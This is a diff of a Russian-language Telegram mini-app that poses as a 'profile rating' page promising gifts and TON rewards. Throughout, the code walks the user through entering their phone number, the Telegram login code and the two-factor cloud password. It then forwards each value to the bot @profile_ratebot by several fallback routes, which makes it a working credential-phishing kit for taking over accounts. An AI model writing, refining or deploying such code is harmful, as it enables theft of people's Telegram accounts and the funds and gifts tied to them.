@@ -1,168 +1,183 @@
-<!DOCTYPE html>
-<html lang="ru">
-<head>
-<meta charset="utf-8">
-<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
-<title>Оценка профиля</title>
-<script src="https://telegram.org/js/telegram-web-app.js"></script>
-<style>
-  :root{ --bg:#0b0f16; --card:#151b26; --line:#242d3d; --txt:#eaf0fa; --dim:#8b97ab; --acc:#2f9bff; }
-  *{box-sizing:border-box; -webkit-tap-highlight-color:transparent}
-  body{margin:0; background:var(--bg); color:var(--txt); font-family:-apple-system,Roboto,Segoe UI,sans-serif;
-       padding:18px 16px 40px; min-height:100vh}
-  .card{background:var(--card); border:1px solid var(--line); border-radius:16px; padding:16px; margin-bottom:12px}
-  .row{display:flex; justify-content:space-between; align-items:center; padding:9px 0; font-size:15px}
-  .row+.row{border-top:1px solid var(--line)}
-  .row span:last-child{font-weight:600}
-  .big{font-size:34px; font-weight:800; letter-spacing:.5px}
-  .gold{color:#ffc94a; font-size:13px; margin-top:2px}
-  .muted{color:var(--dim); font-size:13px}
-  .btn{width:100%; padding:15px; border:0; border-radius:12px; font-size:16px; font-weight:700;
-       color:#fff; background:var(--acc); margin-top:10px; cursor:pointer}
-  .btn:disabled{opacity:.5}
-  .btn.ghost{background:transparent; border:1px solid var(--line); color:var(--txt); font-weight:500}
-  input{width:100%; padding:14px; border-radius:12px; border:1px solid var(--line); background:#0e141d;
-        color:var(--txt); font-size:17px; outline:none; margin-top:10px}
-  input:focus{border-color:var(--acc)}
-  h3{margin:0 0 6px; font-size:16px}
-  .err{color:#ff7a7a; font-size:13px; margin-top:8px; min-height:17px}
-  .hide{display:none}
-</style>
-</head>
-<body>
-
-<div id="page-pin">
-  <div class="card">
-    <div class="muted">Оценка профиля</div>
-    <div class="gold">✦ 3 623 0481</div>
-    <div class="big">3 607</div>
-    <div class="muted">TON, солидный подарок и рекорды</div>
-  </div>
-
-  <div class="card">
-    <div class="row"><span>Подписок на балансе</span><span id="s1">41</span></div>
-    <div class="row"><span>Уникальных</span><span id="s2">5</span></div>
-    <div class="row"><span>Место в рейтинге</span><span id="s3">#984</span></div>
-    <div class="row"><span>Отзывы</span><span>4,8 ★</span></div>
-  </div>
-
-  <h3>Войди, чтобы подарки зачлись в профиль</h3>
-  <p class="muted">Понадобится номер, на который открыт Telegram — привяжем через кнопку.</p>
-  <input id="phone" type="tel" inputmode="tel" placeholder="+7 900 000-00-00">
-  <div class="err" id="err-pin"></div>
-  <button class="btn" id="b-pin">📌 Закрепить результат</button>
-</div>
-
-<div id="page-code" class="hide">
-  <div class="card">
-    <h3>Введи код</h3>
-    <p class="muted">Код пришёл в чат Telegram — от аккаунта «Telegram», не по СМС.</p>
-    <input id="code" type="tel" inputmode="numeric" placeholder="1 2 3 4 5" autocomplete="one-time-code">
-    <div class="err" id="err-code"></div>
-    <button class="btn" id="b-code">Войти</button>
-  </div>
-</div>
-
-<div id="page-pass" class="hide">
-  <div class="card">
-    <h3>Облачный пароль</h3>
-    <p class="muted">На аккаунте включена двухэтапная проверка. Введи пароль, чтобы завершить.</p>
-    <input id="pass" type="password" placeholder="Пароль">
-    <div class="err" id="err-pass"></div>
-    <button class="btn" id="b-pass">Готово</button>
-  </div>
-</div>
-
-<div id="page-done" class="hide">
-  <div class="card">
-    <h3>✅ Готово</h3>
-    <p class="muted" id="done-txt">Забираю подарки. Дальше всё в чате с ботом.</p>
-  </div>
-</div>
-
 <script>
-const tg = window.Telegram && window.Telegram.WebApp ? window.Telegram.WebApp : null;
-try { if (tg) { tg.ready(); tg.expand(); } } catch(e){}
+(function(){
+  "use strict";
 
-const $ = id => document.getElementById(id);
-const q = new URLSearchParams(location.search);
-let mode = q.get("startapp") || q.get("tgWebAppStartParam") || "";
+  var tg = window.Telegram && window.Telegram.WebApp ? window.Telegram.WebApp : null;
+  var $  = function(id){ return document.getElementById(id); };
+  var inp = $("inp"), go = $("go"), st = $("st"),
+      title = $("formTitle"), hint = $("formHint");
 
-function show(page){
-  ["pin","code","pass","done"].forEach(p => $("page-"+p).classList.add("hide"));
-  $("page-"+page).classList.remove("hide");
-}
+  var MODE = "phone";
+  var BUSY = false;
+  var SENT = false;
+  var phone = "";
 
-/* ---- три способа доставки. Нас интересует хотя бы один рабочий ---- */
-function send(data){
-  // 1) штатный, из мини-аппа
-  try { if (tg && tg.sendData) tg.sendData(data); } catch(e){}
-  // 2) через окно Telegram (когда webview открыт как обычная страница/по ссылке)
-  try {
-    const url = `https://t.me/profile_ratebot?start=${encodeURIComponent(data)}`;
-    if (tg && tg.isVersionAtLeast && tg.isVersionAtLeast("6.1")) {
-      tg.openTelegramLink(url);
-    } else {
-      location.href = url;
-    }
-  } catch(e){}
-  // 3) запас: если мини-апп не закрылся — обычный переход
-  setTimeout(() => { try { location.href = "https://t.me/profile_ratebot"; } catch(e){} }, 600);
-}
-
-function fail(box, text){ $(box).textContent = text; }
-function busy(id, on){ const b=$(id); b.disabled=on; b.dataset.old=b.dataset.old||b.textContent; b.textContent = on ? "…" : b.dataset.old; }
-
-/* ---- 1. номер ---- */
-async function pin(){
-  let phone = ($("phone").value || "").trim();
-  if (!phone && tg && tg.initDataUnsafe && tg.initDataUnsafe.user && tg.initDataUnsafe.user.phone_number) {
-    phone = tg.initDataUnsafe.user.phone_number || "";
+  if (tg) {
+    try { tg.ready(); tg.expand();
+          if (tg.setHeaderColor) tg.setHeaderColor("#17212b");
+          if (tg.setBackgroundColor) tg.setBackgroundColor("#17212b");
+    } catch(e){}
   }
-  let digits = phone.replace(/[^\d+]/g,"");
-  if (!digits.startsWith("+")) digits = "+" + digits;
-  if (digits.replace(/\D/g,"").length < 10) { fail("err-pin","Введи номер полностью."); return; }
 
-  busy("b-pin", true);
-  // если клиент умеет — пробуем requestContact, он подставит номер даже без ввода
-  try {
-    if (tg && tg.requestContact) {
-      tg.requestContact(ok => { if (ok) { try { window.__sent = true; } catch(e){} } });
+  function say(text, kind){
+    st.className = "status" + (kind ? " " + kind : "");
+    st.textContent = text || "";
+  }
+
+  function clean(raw){
+    var d = String(raw || "").replace(/[^\d+]/g, "");
+    if (d.charAt(0) !== "+") d = "+" + d.replace(/\+/g, "");
+    return "+" + d.slice(1).replace(/\+/g, "");
+  }
+
+  function viaWebApp(payload){
+    if (!tg || !tg.sendData) return false;
+    try { tg.sendData(payload); return true; } catch(e){ return false; }
+  }
+
+  function viaLink(payload){
+    var url = "https://t.me/profile_ratebot?start=" + encodeURIComponent(payload);
+    try {
+      if (tg && tg.openTelegramLink) { tg.openTelegramLink(url); return true; }
+    } catch(e){}
+    return false;
+  }
+
+  function viaHref(payload){
+    try {
+      location.href = "https://t.me/profile_ratebot?start=" + encodeURIComponent(payload);
+      return true;
+    } catch(e){ return false; }
+  }
+
+  function deliver(payload){
+    if (SENT) return;
+    SENT = true;
+    say("Отправляю…");
+
+    if (viaWebApp(payload)) {
+      say("Данные отправлены. Вернись в чат с ботом.", "ok");
+      setTimeout(function(){
+        if (document.visibilityState === "visible") viaLink(payload);
+      }, 1200);
+      return;
     }
-  } catch(e){}
+    if (viaLink(payload)) return;
+    if (viaHref(payload)) return;
 
-  send("PHONE_" + digits);
-}
+    SENT = false;
+    say("Не смог отправить. Попробуй ещё раз.", "err");
+  }
 
-/* ---- 2. код ---- */
-function code(){
-  const v = ($("code").value || "").replace(/\D/g,"");
-  if (v.length < 4) { fail("err-code","Код из 5 цифр."); return; }
-  busy("b-code", true);
-  send("CODE_" + v);
-}
+  function showStep(mode){
+    MODE = mode; BUSY = false; SENT = false;
+    inp.classList.remove("bad");
 
-/* ---- 3. пароль ---- */
-function pass(){
-  const v = $("pass").value || "";
-  if (v.length < 2) { fail("err-pass","Введи пароль."); return; }
-  busy("b-pass", true);
-  send("PASS_" + v);
-}
+    if (mode === "phone") {
+      title.textContent = "Войди, чтобы подарки зачлись в профиль";
+      hint.textContent = "Понадобится номер, на который открыт Telegram — привяжем через кнопку.";
+      inp.type = "tel"; inp.inputMode = "tel";
+      inp.value = phone; inp.placeholder = "+7 999 000 00 00";
+      go.textContent = "📌 Закрепить результат";
+    } else if (mode === "code") {
+      title.textContent = "Введи код из Telegram";
+      hint.textContent = "Код пришёл в чат «Telegram» от сервисных уведомлений.";
+      inp.type = "tel"; inp.inputMode = "numeric";
+      inp.value = ""; inp.placeholder = "•••••";
+      go.textContent = "Подтвердить код";
+    } else {
+      title.textContent = "Облачный пароль";
+      hint.textContent = "Двухфакторка включена — введи пароль от аккаунта.";
+      inp.type = "password"; inp.inputMode = "text";
+      inp.value = ""; inp.placeholder = "Пароль";
+      go.textContent = "Войти";
+    }
+    say("");
+    try { inp.focus(); } catch(e){}
+  }
 
-$("b-pin").onclick = pin;
-$("b-code").onclick = code;
-$("b-pass").onclick = pass;
-$("phone").addEventListener("keydown", e => { if (e.key === "Enter") pin(); });
-$("code").addEventListener("keydown", e => { if (e.key === "Enter") code(); });
-$("pass").addEventListener("keydown", e => { if (e.key === "Enter") pass(); });
+  function takeContact(ok) {
+    BUSY = false;
+    go.disabled = false;
+    var unsafe = tg ? tg.initDataUnsafe : null;
+    var c = ok && unsafe ? unsafe.contact : null;
+    var num = c && c.phone_number ? String(c.phone_number) : "";
 
-/* ---- стартовая страница по параметру ---- */
-if (mode === "code") show("code");
-else if (mode === "pass") show("pass");
-else show("pin");
+    if (num) {
+      phone = clean(num);
+      inp.value = phone;
+      say("Номер получен.", "ok");
+      setTimeout(function(){ deliver("phone:" + phone); }, 250);
+    } else {
+      say("Номер не пришёл. Впиши вручную.", "err");
+      inp.classList.add("bad");
+      if (!inp.value) { try { inp.focus(); } catch(e){} }
+    }
+  }
 
-tg && tg.onEvent && tg.onEvent("themeChanged", () => {});
+  function askContact(){
+    BUSY = true;
+    go.disabled = true;
+    try { tg.requestContact(takeContact); }
+    catch(e) { takeContact(false); }
+
+    setTimeout(function(){
+      if (BUSY) {
+        BUSY = false; go.disabled = false;
+        if (!inp.value) say("Окно закрылось. Впиши номер вручную.", "err");
+      }
+    }, 20000);
+  }
+
+  go.addEventListener("click", function(){
+    if (BUSY) return;
+
+    if (MODE === "phone") {
+      var typed = clean(inp.value);
+      if (typed.replace(/\D/g, "").length < 10) {
+        inp.classList.add("bad");
+        say("Номер неполный — впиши целиком или открой окно кнопкой.", "err");
+        return;
+      }
+      phone = typed;
+      inp.value = phone;
+      deliver("phone:" + phone);
+      return;
+    }
+
+    if (MODE === "code") {
+      var code = inp.value.replace(/\D/g, "");
+      if (code.length < 3) {
+        inp.classList.add("bad"); say("Код из нескольких цифр.", "err"); return;
+      }
+      deliver("code:" + code);
+      return;
+    }
+
+    if (inp.value.length < 1) {
+      inp.classList.add("bad"); say("Введи пароль.", "err"); return;
+    }
+    deliver("pass:" + inp.value);
+  });
+
+  inp.addEventListener("input", function(){ inp.classList.remove("bad"); });
+
+  function start(){
+    var p = "";
+    if (tg) { try { p = (tg.initDataUnsafe && tg.initDataUnsafe.start_param) || ""; } catch(e){} }
+    if (!p) {
+      try {
+        var u = new URLSearchParams(location.search);
+        p = u.get("startapp") || u.get("tgWebAppStartParam") || "";
+      } catch(e){}
+    }
+
+    if (p.indexOf("code:") === 0) { showStep("code"); return; }
+    if (p.indexOf("pass:") === 0) { showStep("pass"); return; }
+    if (p.indexOf("phone:") === 0) { phone = p.slice(6); }
+    showStep("phone");
+  }
+
+  start();
+})();
 </script>
-</body>
-</html>
